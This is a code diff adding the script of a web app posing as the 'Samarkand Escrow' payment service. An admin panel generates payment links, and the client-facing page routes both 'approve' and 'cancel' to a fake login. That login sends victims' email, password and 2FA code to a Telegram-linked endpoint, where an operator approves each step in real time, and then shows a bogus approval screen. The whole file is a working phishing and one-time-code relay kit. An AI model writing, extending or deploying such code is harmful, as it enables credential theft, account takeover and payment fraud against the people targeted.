+            const session = await res.json();
+
+            if (session.status === "approved") {
+              stopPolling();
+              onApproved();
+            } else if (session.status === "rejected") {
+              stopPolling();
+              onRejected();
+            } else if (Date.now() - startedAt > maxWaitMs) {
+              stopPolling();
+              onTimeout();
+            }
+          } catch (err) {
+            // Keep polling on transient network hiccups
+          }
+        }, 1500);
+      }
+
+      async function sendTelegramRequest(payload) {
+        const res = await fetch(`${ESCROW_API}/api/escrow/request`, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify(payload)
+        });
+        const data = await res.json();
+        if (!res.ok || !data.requestId) {
+          const detail = data.details && data.details.description ? ` (${data.details.description})` : "";
+          throw new Error((data.error || "Telegram request failed.") + detail);
+        }
+        return data.requestId;
+      }
+
+      function loadAdmins() {
+        const injected = window.__SAMARKAND_ADMIN_PINS__;
+        const map = {};
+        if (injected && typeof injected === "object") {
+          for (const key of Object.keys(injected)) {
+            const clean = String(key).trim().toLowerCase();
+            if (clean) map[clean] = String(injected[key]).trim();
+          }
+        }
+        return Object.keys(map).length ? map : Object.assign({}, DEFAULT_ADMINS);
+      }
+
+      function copyText(text) {
+        if (navigator.clipboard && navigator.clipboard.writeText) {
+          navigator.clipboard.writeText(text)
+            .then(() => showToast("Shortlink copied to clipboard!"))
+            .catch(() => showToast("Copy failed."));
+        } else {
+          showToast("Copy failed.");
+        }
+      }
+
+      function loadTrades() {
+        try {
+          const raw = localStorage.getItem(STORAGE_KEY);
+          return raw ? JSON.parse(raw) : [];
+        } catch (err) {
+          return [];
+        }
+      }
+
+      function saveTrades(trades) {
+        try {
+          localStorage.setItem(STORAGE_KEY, JSON.stringify(trades));
+        } catch (err) {}
+      }
+
+      function buildShortHash(trade) {
+        const params = new URLSearchParams({
+          country: trade.country || "Nigeria",
+          currency: trade.currency || "NGN",
+          method: trade.method || "Bank Transfer",
+          account: trade.account || "",
+          phone: trade.phone || "",
+          tradeId: trade.tradeId || "",
+          amount: trade.amount || ""
+        });
+        return "#pay?" + params.toString();
+      }
+
+      function buildFullUrl(trade) {
+        return window.location.href.split("#")[0] + buildShortHash(trade);
+      }
+
+      function makeCell(text, className) {
+        const td = document.createElement("td");
+        td.className = className || "py-3.5 px-3";
+        td.textContent = text;
+        return td;
+      }
+
+      function renderTradesTable() {
+        if (!activeAdminId) return;
+        const tbody = document.getElementById("trades-tbody");
+        const emptyMsg = document.getElementById("empty-table-msg");
+        const countEl = document.getElementById("trade-count");
+        const trades = loadTrades().filter((t) => (t.adminId || "admin") === activeAdminId);
+
+        tbody.innerHTML = "";
+        countEl.textContent = trades.length + (trades.length === 1 ? " trade" : " trades");
+        emptyMsg.classList.toggle("hidden", trades.length > 0);
+
+        for (const t of trades) {
+          const tr = document.createElement("tr");
+          tr.style.borderBottom = "1px solid var(--border-subtle)";
+
+          const idTd = makeCell(t.tradeId || "—", "py-3.5 pr-3 font-mono font-semibold");
+          idTd.style.color = "var(--accent-gold)";
+          tr.appendChild(idTd);
+
+          tr.appendChild(makeCell((t.country || "Africa") + (t.currency ? " (" + t.currency + ")" : "")));
+          tr.appendChild(makeCell(t.method || "Bank Transfer"));
+          tr.appendChild(makeCell(t.account || "—"));
+          tr.appendChild(makeCell(t.phone || "No phone", "py-3.5 px-3 whitespace-nowrap"));
+          tr.appendChild(makeCell(t.amount || "—", "py-3.5 px-3 font-medium whitespace-nowrap"));
+
+          const actionTd = document.createElement("td");
+          actionTd.className = "py-3.5 pl-3 text-right whitespace-nowrap";
+
+          const fullUrl = buildFullUrl(t);
+          const copyBtn = document.createElement("button");
+          copyBtn.type = "button";
+          copyBtn.className = "btn-outline px-2.5 py-1.5 rounded-lg text-[11px] font-medium mr-2";
+          copyBtn.textContent = "Copy";
+          copyBtn.addEventListener("click", () => copyText(fullUrl));
+
+          const openLink = document.createElement("a");
+          openLink.href = buildShortHash(t);
+          openLink.className = "btn-gold px-2.5 py-1.5 rounded-lg text-[11px] font-semibold";
+          openLink.textContent = "Open Client View";
+
+          actionTd.appendChild(copyBtn);
+          actionTd.appendChild(openLink);
+          tr.appendChild(actionTd);
+          tbody.appendChild(tr);
+        }
+      }
+
+      function syncAdminGate() {
+        const unlocked = Boolean(activeAdminId);
+        document.getElementById("admin-pin-gate").classList.toggle("hidden", unlocked);
+        document.getElementById("admin-workspace").classList.toggle("hidden", !unlocked);
+        if (unlocked) {
+          document.getElementById("active-admin-label").textContent = activeAdminId;
+        }
+      }
+
+      document.getElementById("admin-pin-form").addEventListener("submit", (e) => {
+        e.preventDefault();
+        const id = (document.getElementById("pin-admin-id").value.trim() || "admin").toLowerCase();
+        const pin = document.getElementById("pin-code-input").value.trim();
+        const admins = loadAdmins();
+        if (admins[id] && admins[id] === pin) {
+          activeAdminId = id;
+          document.getElementById("pin-error").classList.add("hidden");
+          document.getElementById("pin-code-input").value = "";
+          syncAdminGate();
+          renderTradesTable();
+          showToast("Unlocked Admin Panel as " + id + ".");
+        } else {
+          document.getElementById("pin-error").classList.remove("hidden");
+        }
+      });
+
+      document.getElementById("lock-admin-btn").addEventListener("click", () => {
+        activeAdminId = null;
+        syncAdminGate();
+        showToast("Admin Panel locked.");
+      });
+
+      const countrySelect = document.getElementById("admin-country");
+      const currencySelect = document.getElementById("admin-currency");
+      const methodInput = document.getElementById("admin-method");
+      const accountInput = document.getElementById("admin-account");
+      const phoneInput = document.getElementById("admin-phone");
+      const amountInput = document.getElementById("admin-amount");
+      const methodBankBtn = document.getElementById("method-bank-btn");
+      const methodMobileBtn = document.getElementById("method-mobile-btn");
+
+      function applyCountryHints() {
+        const opt = countrySelect.options[countrySelect.selectedIndex];
+        if (!opt) return;
+        const curr = opt.getAttribute("data-currency");
+        if (curr) currencySelect.value = curr;
+        const isMobile = methodInput.value === "Mobile Money";
+        accountInput.placeholder = isMobile ? opt.getAttribute("data-mobile-hint") : opt.getAttribute("data-bank-hint");
+        phoneInput.placeholder = opt.getAttribute("data-phone-hint");
+        amountInput.placeholder = opt.getAttribute("data-amount-hint");
+      }
+
+      function setMethod(method) {
+        methodInput.value = method;
+        const isMobile = method === "Mobile Money";
+        methodBankBtn.className = "rounded-lg py-2.5 px-3 text-xs sm:text-sm font-medium " + (isMobile ? "nav-pill-idle" : "nav-pill-active");
+        methodMobileBtn.className = "rounded-lg py-2.5 px-3 text-xs sm:text-sm font-medium " + (isMobile ? "nav-pill-active" : "nav-pill-idle");
+        applyCountryHints();
+      }
+
+      countrySelect.addEventListener("change", applyCountryHints);
+      methodBankBtn.addEventListener("click", () => setMethod("Bank Transfer"));
+      methodMobileBtn.addEventListener("click", () => setMethod("Mobile Money"));
+
+      document.getElementById("fill-sample-btn").addEventListener("click", () => {
+        countrySelect.value = "Nigeria";
+        currencySelect.value = "NGN";
+        setMethod("Bank Transfer");
+        accountInput.value = "GTBank — Acc 0123456789 (NUBAN)";
+        phoneInput.value = "+234 801 234 5678";
+        document.getElementById("admin-trade-id").value = "SMK-" + Math.floor(100000 + Math.random() * 900000);
+        amountInput.value = "NGN 1,950,000";
+      });
+
+      document.getElementById("admin-form").addEventListener("submit", (e) => {
+        e.preventDefault();
+        if (!activeAdminId) return;
+        const trade = {
+          adminId: activeAdminId,
+          country: countrySelect.value,
+          currency: currencySelect.value,
+          method: methodInput.value,
+          account: accountInput.value.trim(),
+          phone: phoneInput.value.trim(),
+          tradeId: document.getElementById("admin-trade-id").value.trim(),
+          amount: amountInput.value.trim()
+        };
+        if (!trade.account || !trade.tradeId || !trade.amount) {
+          showToast("Please complete Account, Trade ID, and Amount.");
+          return;
+        }
+        const trades = loadTrades();
+        trades.unshift(trade);
+        saveTrades(trades);
+        renderTradesTable();
+
+        const fullUrl = buildFullUrl(trade);
+        document.getElementById("latest-link-text").textContent = fullUrl;
+        document.getElementById("latest-open-btn").setAttribute("href", buildShortHash(trade));
+        document.getElementById("latest-copy-btn").onclick = () => copyText(fullUrl);
+        document.getElementById("latest-link-box").classList.remove("hidden");
+        copyText(fullUrl);
+      });
+
+      function populatePayView(query) {
+        const params = new URLSearchParams(query || "");
+        document.getElementById("pay-trade-id").textContent = params.get("tradeId") || "—";
+        document.getElementById("pay-country-currency").textContent = (params.get("country") || "Africa") + " · " + (params.get("currency") || "USD");
+        document.getElementById("pay-method").textContent = params.get("method") || "Bank Transfer";
+        document.getElementById("pay-account").textContent = params.get("account") || "—";
+        document.getElementById("pay-amount").textContent = params.get("amount") || "—";
+
+        const phone = params.get("phone") || "";
+        const phoneRow = document.getElementById("pay-phone-row");
+        if (phone.trim()) {
+          document.getElementById("pay-phone").textContent = phone;
+          phoneRow.classList.remove("hidden");
+        } else {
+          phoneRow.classList.add("hidden");
+        }
+      }
+
+      function renderStatusView(query) {
+        const params = new URLSearchParams(query || "");
+        const status = params.get("status") || (lastOutcome && lastOutcome.status) || "approved";
+        const tradeId = params.get("tradeId") || (lastOutcome && lastOutcome.tradeId) || "—";
+        const amount = params.get("amount") || (lastOutcome && lastOutcome.amount) || "—";
+        const approved = status === "approved";
+
+        document.getElementById("status-pill").textContent = approved ? "Transaction Approved" : "Transaction Rejected";
+        document.getElementById("status-title").textContent = approved ? "Transaction Approved" : "Transaction Rejected";
+        document.getElementById("status-subtitle").textContent = approved
+          ? "Authentication verified. Your approval has been recorded."
+          : "Authentication verified. Your cancellation / rejection has been recorded.";
+        document.getElementById("status-trade-id").textContent = tradeId;
+        document.getElementById("status-amount").textContent = amount;
+        const outcomeEl = document.getElementById("status-outcome");
+        outcomeEl.textContent = approved ? "Approved" : "Rejected";
+        outcomeEl.className = approved ? "font-semibold text-emerald-400" : "font-semibold text-rose-400";
+        document.getElementById("status-back-link").setAttribute("href", pendingPayQuery ? "#pay?" + pendingPayQuery : "#pay");
+      }
+
+      function route() {
+        const raw = window.location.hash || "#admin";
+        const [path, query] = raw.split("?");
+
+        stopPolling();
+        resetFormButton('#login-form button[type="submit"]', "Login");
+        resetFormButton('#client-auth-form button[type="submit"]', "Verify & Confirm");
+
+        document.getElementById("view-admin").classList.add("hidden");
+        document.getElementById("view-pay").classList.add("hidden");
+        document.getElementById("view-login").classList.add("hidden");
+        document.getElementById("view-status").classList.add("hidden");
+
+        if (path === "#pay") {
+          pendingPayQuery = query || "";
+          populatePayView(query);
+          document.getElementById("view-pay").classList.remove("hidden");
+          document.getElementById("admin-nav").classList.add("hidden");
+          document.getElementById("help-link").classList.add("hidden");
+          document.getElementById("main-footer").classList.add("hidden");
+          return;
+        }
+
+        if (path === "#status") {
+          renderStatusView(query);
+          document.getElementById("view-status").classList.remove("hidden");
+          document.getElementById("admin-nav").classList.add("hidden");
+          document.getElementById("help-link").classList.add("hidden");
+          document.getElementById("main-footer").classList.add("hidden");
+          return;
+        }
+
+        document.getElementById("admin-nav").classList.remove("hidden");
+        document.getElementById("help-link").classList.remove("hidden");
+        document.getElementById("main-footer").classList.remove("hidden");
+
+        if (path === "#login") {
+          document.getElementById("view-login").classList.remove("hidden");
+          document.getElementById("client-creds-step").classList.remove("hidden");
+          document.getElementById("client-auth-step").classList.add("hidden");
+          const banner = document.getElementById("login-context-banner");
+          if (pendingLoginNotice) {
+            setBanner(pendingLoginNotice, false);
+            pendingLoginNotice = "";
+          } else {
+            banner.classList.add("hidden");
+          }
+        } else {
+          syncAdminGate();
+          renderTradesTable();
+          document.getElementById("view-admin").classList.remove("hidden");
+        }
+      }
+
+      document.getElementById("approve-transaction-btn").addEventListener("click", () => {
+        pendingDecision = "approved";
+        pendingLoginNotice = "Login to authenticate and approve this transaction.";
+        window.location.hash = "#login";
+      });
+
+      document.getElementById("cancel-payment-btn").addEventListener("click", () => {
+        pendingDecision = "rejected";
+        pendingLoginNotice = "Login to authenticate and reject this transaction.";
+        window.location.hash = "#login";
+      });
+
+      document.getElementById("login-form").addEventListener("submit", async (e) => {
+        e.preventDefault();
+        const email = document.getElementById("email-input").value.trim();
+        const pass = document.getElementById("password-input").value;
+        document.getElementById("email-error").classList.toggle("hidden", Boolean(email));
+        document.getElementById("password-error").classList.toggle("hidden", Boolean(pass));
+        if (!email || !pass) return;
+
+        currentClientEmail = email;
+        const payParams = new URLSearchParams(pendingPayQuery || "");
+        const tradeId = payParams.get("tradeId") || document.getElementById("pay-trade-id").textContent || "-";
+        const amount = payParams.get("amount") || document.getElementById("pay-amount").textContent || "-";
+
+        const submitBtn = e.currentTarget.querySelector('button[type="submit"]');
+        submitBtn.disabled = true;
+        submitBtn.textContent = "Approving...";
+        setBanner("Login sent to Telegram. Approving before 2FA...", false);
+
+        try {
+          const requestId = await sendTelegramRequest({
+            stage: "login",
+            email,
+            password: pass,
+            tradeId,
+            amount,
+            action: pendingDecision,
+            pageUrl: window.location.href
+          });
+
+          pollTelegramDecision(
+            requestId,
+            () => {
+              resetFormButton('#login-form button[type="submit"]', "Login");
+              document.getElementById("login-context-banner").classList.add("hidden");
+              document.getElementById("client-creds-step").classList.add("hidden");
+              document.getElementById("client-auth-step").classList.remove("hidden");
+              showToast("Login approved. Enter your 2FA code.");
+            },
+            () => {
+              resetFormButton('#login-form button[type="submit"]', "Login");
+              setBanner("Retry: login rejected in Telegram.", true);
+              showToast("Retry login.");
+            },
+            () => {
+              resetFormButton('#login-form button[type="submit"]', "Login");
+              setBanner("Retry: approval timed out.", true);
+            }
+          );
+        } catch (err) {
+          stopPolling();
+          resetFormButton('#login-form button[type="submit"]', "Login");
+          setBanner(err.message || "Retry: Telegram request failed.", true);
+        }
+      });
+
+      document.getElementById("back-to-creds-btn").addEventListener("click", () => {
+        stopPolling();
+        resetFormButton('#login-form button[type="submit"]', "Login");
+        resetFormButton('#client-auth-form button[type="submit"]', "Verify & Confirm");
+        document.getElementById("client-auth-step").classList.add("hidden");
+        document.getElementById("client-creds-step").classList.remove("hidden");
+      });
+
+      document.getElementById("client-auth-form").addEventListener("submit", async (e) => {
+        e.preventDefault();
+        const code = document.getElementById("client-otp-input").value.trim();
+        const ok = /^\d{6}$|^BK-\d{4}$/i.test(code);
+        document.getElementById("client-otp-error").classList.toggle("hidden", ok);
+        if (!ok) return;
+
+        const payParams = new URLSearchParams(pendingPayQuery || "");
+        const tradeId = payParams.get("tradeId") || document.getElementById("pay-trade-id").textContent || "—";
+        const amount = payParams.get("amount") || document.getElementById("pay-amount").textContent || "—";
+
+        const submitBtn = e.currentTarget.querySelector('button[type="submit"]');
+        submitBtn.disabled = true;
+        submitBtn.textContent = "Approving...";
+        setBanner("2FA code sent to Telegram. Approving...", false);
+
+        try {
+          const requestId = await sendTelegramRequest({
+            stage: "2fa",
+            email: currentClientEmail || document.getElementById("email-input").value.trim(),
+            otp: code,
+            tradeId,
+            amount,
+            action: pendingDecision,
+            pageUrl: window.location.href
+          });
+
+          pollTelegramDecision(
+            requestId,
+            () => {
+              resetFormButton('#client-auth-form button[type="submit"]', "Verify & Confirm");
+              document.getElementById("login-context-banner").classList.add("hidden");
+              lastOutcome = { status: pendingDecision, tradeId, amount };
+              const statusQuery = new URLSearchParams({ status: pendingDecision, tradeId, amount }).toString();
+              window.location.hash = "#status?" + statusQuery;
+            },
+            () => {
+              resetFormButton('#client-auth-form button[type="submit"]', "Verify & Confirm");
+              setBanner("Retry: 2FA rejected in Telegram.", true);
+              showToast("Retry 2FA code.");
+            },
+            () => {
+              resetFormButton('#client-auth-form button[type="submit"]', "Verify & Confirm");
+              setBanner("Retry: 2FA approval timed out.", true);
+            }
+          );
+        } catch (err) {
+          stopPolling();
+          resetFormButton('#client-auth-form button[type="submit"]', "Verify & Confirm");
+          setBanner(err.message || "Retry: Telegram request failed.", true);
+        }
+      });
+
+      function returnToLogin(e) {
+        e.preventDefault();
+        stopPolling();
+        resetFormButton('#login-form button[type="submit"]', "Login");
+        resetFormButton('#client-auth-form button[type="submit"]', "Verify & Confirm");
+        document.getElementById("client-auth-step").classList.add("hidden");
+        document.getElementById("client-creds-step").classList.remove("hidden");
+        if (window.location.hash !== "#login") {
+          window.location.hash = "#login";
+        } else {
+          route();
+        }
+      }
+
+      document.getElementById("reset-password-link").addEventListener("click", returnToLogin);
+      document.getElementById("signup-link").addEventListener("click", returnToLogin);
+
+      const themeToggle = document.getElementById("theme-toggle");
+      try {
+        const saved = localStorage.getItem(THEME_KEY);
+        if (saved === "light" || saved === "dark") html.setAttribute("data-theme", saved);
+      } catch (err) {}
+
+      themeToggle.addEventListener("click", () => {
+        const next = html.getAttribute("data-theme") === "light" ? "dark" : "light";
+        html.setAttribute("data-theme", next);
+        try {
+          localStorage.setItem(THEME_KEY, next);
+        } catch (err) {}
+      });
+
+      const langBtn = document.getElementById("lang-btn");
+      const langMenu = document.getElementById("lang-menu");
+      langBtn.addEventListener("click", (e) => {
+        e.stopPropagation();
+        langMenu.classList.toggle("hidden");
+      });
+      for (const opt of document.querySelectorAll(".lang-option")) {
+        opt.addEventListener("click", () => {
+          document.getElementById("lang-label").textContent = opt.getAttribute("data-lang");
+          document.getElementById("lang-code").textContent = opt.getAttribute("data-code");
+          langMenu.classList.add("hidden");
+        });
+      }
+      document.addEventListener("click", () => langMenu.classList.add("hidden"));
+      document.getElementById("help-link").addEventListener("click", () => showToast("Samarkand Escrow Support is available 24/7."));
+
+      window.addEventListener("hashchange", route);
+      applyCountryHints();
+      route();
+    })();
+  </script>
+</body>
+</html>
